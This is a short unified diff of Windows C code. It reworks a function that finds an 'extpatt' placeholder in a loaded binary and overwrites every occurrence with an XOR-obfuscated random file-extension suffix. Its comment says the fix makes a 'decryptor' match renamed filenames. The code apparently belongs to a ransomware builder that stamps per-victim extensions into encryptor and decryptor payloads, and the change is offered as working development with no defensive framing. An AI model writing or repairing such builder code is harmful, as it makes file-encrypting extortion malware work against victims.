@@ -31,8 +31,20 @@ void gen_suffix(void) {
 }
 BYTE* find_needle(BYTE* haystack, size_t haystack_length, BYTE* needle, size_t needle_length);
 void patch_ext(BYTE* mem, DWORD dwSize) {
-    BYTE* eo = find_needle(mem, dwSize, (BYTE*)L"extpatt", 14);
-    if (eo) { int n = lstrlenW(g_suffix); for (int i = 0; i < n; i++) ((WCHAR*)eo)[i] = (WCHAR)(g_suffix[i] ^ (WCHAR)(0x39 + i * 7)); ((WCHAR*)eo)[n] = 0; }
+    /* patch EVERY occurrence: /GL+LTCG can duplicate the g_ext literal across
+       sections; patching only the first left the code's private copy unpatched,
+       so the decryptor decoded a stale extension and never matched filenames */
+    BYTE* scan = mem; size_t left = dwSize;
+    int n = lstrlenW(g_suffix);
+    for (;;) {
+        BYTE* eo = find_needle(scan, left, (BYTE*)L"extpatt", 14);
+        if (!eo) break;
+        for (int i = 0; i < n; i++) ((WCHAR*)eo)[i] = (WCHAR)(g_suffix[i] ^ (WCHAR)(0x39 + i * 7));
+        ((WCHAR*)eo)[n] = 0;
+        size_t done = (size_t)(eo - scan) + 14;
+        scan = eo + 14; left = (size_t)(dwSize - (eo - mem) - 14);
+        if ((LONG)left <= 0) break;
+    }
 }
 
 
